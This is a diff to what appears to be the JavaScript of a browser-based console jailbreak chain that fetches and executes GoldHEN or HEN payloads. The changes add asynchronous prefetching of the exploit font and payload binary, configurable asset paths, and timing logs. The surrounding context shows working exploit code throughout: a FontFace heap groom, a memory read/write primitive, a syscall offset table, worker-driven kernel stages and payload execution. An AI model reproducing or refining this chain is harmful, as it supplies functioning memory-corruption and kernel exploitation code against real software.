@@ -67,7 +67,56 @@
     || window.selectedPayload === "hen") ? "hen" : "goldhen";
   var PAYLOAD_URL = PAYLOAD_KIND === "hen" ? "bin/hen.bin" : "bin/goldhen.bin";
   window.__gr1405Payload = PAYLOAD_KIND;
+
+  /* Asset base. The production page is at the site root and says nothing,
+     so every path is relative to the document as before. A page that
+     lives lower down (experimental/) sets window.__grAssetBase and gets
+     the same files, one level up. */
+  var AB = (typeof window.__grAssetBase === "string") ? window.__grAssetBase : "";
+  function asset(p) { return AB + p; }
+  PAYLOAD_URL = asset(PAYLOAD_URL);
   var lastActivity = Date.now();
+
+  /* ---- the two big files, fetched while the exploit works ------------
+     The font and the 326 KB payload used to be fetched with a
+     SYNCHRONOUS XMLHttpRequest inside the heap groom -- a blocking read
+     in the middle of the window that decides the outcome. Asking for
+     them as soon as this file is parsed takes the wait off the critical
+     path: the bytes are already in memory by the time the chain gets
+     there, and if a request did not land in time the old blocking read
+     still runs, so nothing that used to work stops working. */
+  var T0 = Date.now();
+  var PRE = { font: null, payload: null, tFont: -1, tPayload: -1, pending: {} };
+  function fms() { return Date.now() - T0; }
+  function prefetchBytes(url, key) {
+    PRE.pending[key] = new Promise(function (res) {
+      /* a request that never answers must not hold the run hostage: the
+         chain starts anyway after this, and the old blocking read takes
+         over */
+      try { setTimeout(function () { res(PRE[key] || null); }, 10000); } catch (e) {}
+      try {
+        var x = new XMLHttpRequest();
+        x.open("GET", url, true);
+        x.responseType = "arraybuffer";
+        x.onload = function () {
+          try {
+            if (x.response) {
+              var b = new Uint8Array(x.response);
+              if (b.length) {
+                PRE[key] = b;
+                if (key === "payload") PRE.tPayload = fms(); else PRE.tFont = fms();
+              }
+            }
+          } catch (e) {}
+          res(PRE[key] || null);
+        };
+        x.onerror = function () { res(null); };
+        x.send(null);
+      } catch (e) { res(null); }
+    });
+  }
+  prefetchBytes(asset("fonts/f1405.ttf"), "font");
+  prefetchBytes(PAYLOAD_URL, "payload");
 
   /* Send the log tail to the opt-in Discord webhook (load.html sets
      window.__grSendWebhook from ?webhook=...). Used for STARTED, each
@@ -180,7 +229,8 @@
     lastActivity = Date.now();
     if (tag === "X1408S-DONE") {
       TERM.done = true;
-      state(PAYLOAD_KIND === "hen" ? "HEN launched" : "GoldHEN launched");
+      state((PAYLOAD_KIND === "hen" ? "HEN launched" : "GoldHEN launched")
+            + " in " + fms() + " ms");
       finish(true);
       return;
     }
@@ -260,17 +310,22 @@ installThen(FontFace.prototype);
 function newFamilyIn(win,doc,tag){ var f=tag+"_"+Date.now()+"_"+fired; var face=new win.FontFace(f,"local(Helvetica)"); void face.loaded; doc.fonts.add(face); fam=f; ctx=doc.createElement("canvas").getContext("2d"); pool=[]; armed=true; ctx.font="10px "+f; ctx.measureText("a"); }
 function run(){
   try{
+    plog("X1408S-T","run t="+fms()+"ms");
     var L=850;
     var ifr=document.createElement("iframe"); ifr.style.display="none"; document.body.appendChild(ifr);
     var iw=ifr.contentWindow; var idoc=ifr.contentDocument||iw.document;
     if(iw && iw.FontFace) installThen(iw.FontFace.prototype);
     plog("X1408S-IFRAME","iw="+(!!iw)+" idoc="+(!!idoc));
         var fontAb=null;
-    try{ var fx=new XMLHttpRequest(); fx.open("GET","fonts/f1405.ttf",false); fx.responseType="arraybuffer"; fx.send(); if(fx.response) fontAb=fx.response; }catch(e){ plog("X1408S-FX1",String(e)); }
+    if(PRE.font){ fontAb=PRE.font.buffer; plog("X1408S-FONTPRE","len="+PRE.font.length+" ms="+PRE.tFont); }
     if(!fontAb){
-      try{ var fy=new XMLHttpRequest(); fy.open("GET","fonts/f1405.ttf",false); fy.overrideMimeType("text/plain; charset=x-user-defined"); fy.send(); var rt=fy.responseText; var fb=new Uint8Array(rt.length); for(var fi=0;fi<rt.length;fi++) fb[fi]=rt.charCodeAt(fi)&0xff; fontAb=fb.buffer; }catch(e2){ plog("X1408S-FX2",String(e2)); }
+      try{ var fx=new XMLHttpRequest(); fx.open("GET",asset("fonts/f1405.ttf"),false); fx.responseType="arraybuffer"; fx.send(); if(fx.response) fontAb=fx.response; }catch(e){ plog("X1408S-FX1",String(e)); }
+    }
+    if(!fontAb){
+      try{ var fy=new XMLHttpRequest(); fy.open("GET",asset("fonts/f1405.ttf"),false); fy.overrideMimeType("text/plain; charset=x-user-defined"); fy.send(); var rt=fy.responseText; var fb=new Uint8Array(rt.length); for(var fi=0;fi<rt.length;fi++) fb[fi]=rt.charCodeAt(fi)&0xff; fontAb=fb.buffer; }catch(e2){ plog("X1408S-FX2",String(e2)); }
     }
     if(fontAb){ srcView=new Uint8Array(fontAb); plog("X1408S-FONT","len="+srcView.length); } else { plog("X1408S-FONT","FAIL"); }
+    plog("X1408S-T","font t="+fms()+"ms");
     var fam2="Z"+Date.now(); var face2=new window.FontFace(fam2, srcView); document.fonts.add(face2); plog("X1408S-FACE2","fam2="+fam2);
     mode=1; newFamilyIn(window,document,"S1");
 
@@ -583,7 +638,28 @@ function run(){
             plog("X1408S-API","bigLen="+big.byteLength+" base=0x"+RW.base.toString(16));
             plog("X1408S-TEST","hew="+t1+" refc="+t2+" mod="+sigHex+" hew2="+t4+" mod2="+sig2Hex);
             window.RW=RW; window.RW_READY=true;
-            try{ var gx=new XMLHttpRequest(); gx.open("GET",PAYLOAD_URL,false); gx.overrideMimeType("text/plain; charset=x-user-defined"); gx.send(null); var gt=gx.responseText; var gb=new Uint8Array(gt.length); for(var gi=0;gi<gt.length;gi++) gb[gi]=gt.charCodeAt(gi)&0xff; window.__GOLDBIN=gb; plog("X1408S-GOLDFETCH","kind="+PAYLOAD_KIND+" len="+gb.length+" h="+Array.prototype.slice.call(gb,0,8).join(",")); }catch(e){ window.__GOLDBIN=null; plog("X1408S-GOLDFETCHERR",String(e)); }
+            try{ var gb=null;
+              if(PRE.payload){ gb=PRE.payload; window.__GOLDBIN=gb; plog("X1408S-GOLDFETCHPRE","kind="+PAYLOAD_KIND+" len="+gb.length+" ms="+PRE.tPayload); }
+              if(!gb){
+                /* Not here yet: ask for it WITHOUT blocking. The exec
+                   below waits for this promise, and by then the kernel
+                   stage has given the network plenty of time. The
+                   blocking read is out of the critical path -- that is
+                   the whole point. */
+                window.__GOLDBIN_P=new Promise(function(res){
+                  var done=false; var fin=function(){ if(!done){ done=true; res(); } };
+                  try{ setTimeout(fin,30000); }catch(e){}
+                  try{
+                    var gx=new XMLHttpRequest(); gx.open("GET",PAYLOAD_URL,true);
+                    gx.overrideMimeType("text/plain; charset=x-user-defined");
+                    gx.onload=function(){ try{ var gt=gx.responseText; var b=new Uint8Array(gt.length); for(var gi=0;gi<gt.length;gi++) b[gi]=gt.charCodeAt(gi)&0xff; window.__GOLDBIN=b; plog("X1408S-GOLDFETCH","kind="+PAYLOAD_KIND+" len="+b.length+" h="+Array.prototype.slice.call(b,0,8).join(",")); }catch(e){} fin(); };
+                    gx.onerror=function(){ fin(); };
+                    gx.send(null);
+                  }catch(e){ fin(); }
+                });
+                plog("X1408S-GOLDFETCHWAIT","kind="+PAYLOAD_KIND+" (not blocking)");
+              }
+            }catch(e){ window.__GOLDBIN=null; plog("X1408S-GOLDFETCHERR",String(e)); }
             var SYSOFF={1:432,2:2240,3:2176,4:-32,5:128,6:7472,7:4768,10:1952,12:-1984,15:4480,20:4736,23:-512,24:7408,25:-1056,27:7824,28:5952,29:2640,30:4320,31:6576,32:368,33:-704,34:1888,35:1536,36:3648,37:6080,39:-416,41:720,42:288,43:-960,44:3200,47:-800,49:5616,50:2336,53:192,54:5888,55:4256,56:1664,59:816,65:7024,73:-1952,74:0,75:1408,78:4128,79:5216,80:-1824,83:688,86:3232,89:560,90:3984,92:-672,93:5184,95:4832,96:256,97:5984,98:-768,99:5312,100:-864,101:3264,102:-1728,104:6800,105:-1120,106:7056,113:6176,114:-480,116:-896,117:-256,118:-1536,120:3456,121:2736,122:3392,124:2992,125:-1888,126:4576,127:4160,128:2144,131:3424,133:4960,134:3360,135:2448,136:2208,137:2576,138:6928,140:2896,141:1696,147:2928,165:5856,182:1760,183:592,188:1376,189:1792,190:-448,191:7568,192:7376,194:4512,195:3328,196:7792,202:1632,203:7600,204:1248,206:1600,209:5120,232:1216,233:-64,234:3616,235:2512,236:-1344,237:7984,238:-128,239:7184,240:7120,251:953,253:6768,272:2960,289:1344,290:2048,310:-224,315:656,324:7088,325:7856,327:-576,328:4352,329:6736,330:4032,331:3520,332:784,333:7696,334:6704,340:-736,341:4608,343:5392,345:6864,346:3920,362:6144,363:2608,379:1152,392:7280,393:-320,397:-96,400:7728,401:-288,402:624,403:3712,404:5088,405:2672,406:7152,407:3136,408:2864,416:7216,417:3168,421:3060,422:4896,423:-1088,429:5552,430:-1664,431:848,432:-992,433:6608,434:3856,435:7440,441:-1920,442:-1856,443:-608,444:-192,454:464,455:336,456:3296,464:3552,466:4992,475:1728,476:3024,477:6208,478:5584,479:4928,480:2480,481:3776,482:752,483:1824,486:-160,487:400,488:1056,499:496,522:4640,532:7344,533:7888,534:-1600,535:5424,536:5680,538:-1216,539:-1024,540:5648,541:224,542:-384,543:2272,544:1472,545:4416,546:5152,547:6512,548:32,549:6480,550:-1696,551:4544,552:2384,553:2304,554:160,555:-1440,556:-1312,557:6960,558:1184,559:3584,560:5280,563:-1472,564:3952,565:4864,566:2080,567:4224,572:6832,585:880,586:1920,587:4800,588:-1376,591:-1632,592:6448,593:1440,594:-544,595:1024,596:-1184,598:6112,599:-1280,600:1088,601:3104,602:1504,603:3488,604:1568,605:2832,606:5344,607:5456,608:1120,610:1984,611:4192,612:-1152,613:7536,615:3680,616:2768,617:4384,618:6544,619:6016,620:-1248,622:-1504,623:-1568,624:1312,625:4064,626:7312,627:528,628:96,629:2416,630:7632,632:6048,633:8016,634:6672,635:2544,636:-640,637:912,638:4448,639:6640,640:4288,641:6896,642:4096,643:-1760,646:4672,647:6416,648:-928,649:7664,652:5024,653:3888,654:-1408,655:2016,656:-832,657:7920,658:5488,659:5248,660:3744,661:4704,662:5056,663:2800,664:7760,665:7952,666:7248,667:7504,668:2112,669:1280,670:64,671:5520,672:2704,673:1856,674:-1792,675:-352,676:5920,677:6992};
             var mp=RW.read64(bse+0x3cf58b8n);
             var SCR=hit.acc+0x60n;
@@ -707,7 +783,7 @@ function run(){
                 plog("X1408S-WENTER","workerProbe start");
                 try{ doSys(20,0n,0n,0n,0n,0n,pg398++); ourPid=RW.read32(SCR)>>>0; plog("X1408S-G-T0","getpid rv=0x"+ourPid.toString(16)+" pg="+pg398); }catch(e){ plog("X1408S-G-T0ERR",String(e)); }
                 plog("X1408S-WORKER-SPAWN","url=js/rpc_worker_1405.js");
-                try{ worker398=new Worker("js/rpc_worker_1405.js"); }catch(e){ plog("X1408S-WSPAWNERR",String(e)); return; }
+                try{ worker398=new Worker(asset("js/rpc_worker_1405.js")); }catch(e){ plog("X1408S-WSPAWNERR",String(e)); return; }
                 plog("X1408S-WORKER-SPAWNED","ok");
                 keep.push(worker398);
                 rpc398=makeRpc398(worker398);
@@ -878,7 +954,7 @@ function run(){
                   var w2pairs=[[0x1337beef,0x4242cafe],[0x2b2b2b2b,0x51515151],[0x6a6a6a6a,0x23232323]];
                   for(var w2i=0; w2i<w2pairs.length && !rig2; w2i++){
                     try{
-                      w2=new Worker("js/rpc_worker_1405.js"); keep.push(w2);
+                      w2=new Worker(asset("js/rpc_worker_1405.js")); keep.push(w2);
                       rpc402=makeRpc398(w2);
                       rig2=await makeWorkerRig(rpc402,w2,w2pairs[w2i][0],w2pairs[w2i][1],"w2_"+w2i);
                     }catch(e){ plog("X1408S-W2TRY","i="+w2i+" err="+String(e)); }
@@ -952,7 +1028,7 @@ function run(){
                   var parkSpecs=new Array(PARK_N);
                   await Promise.all(Array.apply(null,{length:PARK_N}).map(function(_,piw){
                     return (async function(){
-                      var ww=new Worker("js/rpc_worker_1405.js"); keep.push(ww);
+                      var ww=new Worker(asset("js/rpc_worker_1405.js")); keep.push(ww);
                       var rc=makeRpc398(ww);
                       await rc("ping");
                       var lo=(0x50000000 + piw*0x20000)>>>0, hi=(0x60000000 + piw*0x20000)>>>0;
@@ -1596,6 +1672,10 @@ function run(){
                                     var f1n=rq(fdOf+8n), f2n=rq(fdOf+16n);
                                     ;
                                   } else { ; }
+                                  /* the payload is on its way; wait for it here,
+                                     not with a blocking read in the middle of
+                                     the groom */
+                                  if(window.__GOLDBIN_P){ try{ await window.__GOLDBIN_P; }catch(e){} }
                                   var gbk=window.__GOLDBIN;
                                   if(gbk && gbk.length>1000 && PAY!==0n){
                                     var gEntry=(5+(gbk[1]|(gbk[2]<<8)|(gbk[3]<<16)|(gbk[4]<<24)))>>>0;
@@ -1898,7 +1978,13 @@ function run(){
                                      (pgR -> p29r -> mr) completing is the real "payload launched"
                                      signal: mr is only assigned when every gate above passed and
                                      the final exec stub ran. */
-                                  if(typeof mr!=="undefined"){ plog("X1408S-DONE","ok payload="+PAYLOAD_KIND); }
+                                  plog("X1408S-T","exec t="+fms()+"ms");
+                                  if(typeof mr!=="undefined"){
+                                    /* the host wants to know when the payload is
+                                       actually running -- only when it really is */
+                                    try{ if(typeof window.__gr1405Done==="function") window.__gr1405Done(fms()); }catch(e){}
+                                    plog("X1408S-DONE","ok payload="+PAYLOAD_KIND);
+                                  }
                                   else { plog("X1408S-NOWIN","payload exec did not complete (mr unset)"); }
                                   ;
                                   ;
@@ -1942,7 +2028,13 @@ function run(){
 }
 
 var __started=false;
-function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){} setTimeout(run,0); }
+function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){}
+  /* The font is on its way already. Waiting for it here is cheaper than
+     the blocking read the chain used to do at the start of run(). If the
+     request never lands, run() starts anyway and falls back to the old
+     read. */
+  if(PRE.pending.font){ PRE.pending.font.then(function(){ run(); }); } else { setTimeout(run,0); }
+}
 /* auto-run: host has no ROOT button -- see the end of this file. */
   try { window.__go = __go; } catch (eGo) {}
 
